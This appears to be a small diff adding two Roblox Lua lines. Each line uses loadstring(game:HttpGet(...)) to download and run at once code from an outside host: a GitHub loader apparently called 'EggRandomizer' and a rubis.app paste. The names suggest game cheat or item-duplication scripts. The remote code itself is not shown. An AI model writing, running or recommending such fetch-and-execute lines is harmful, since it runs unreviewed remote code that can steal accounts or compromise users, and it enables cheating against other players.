@@ -1,0 +1,3 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/DupeNew/loader/refs/heads/main/EggRandomizer"))()
+
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/dsXT0ZyVP4Jw8GgP/raw", true))()
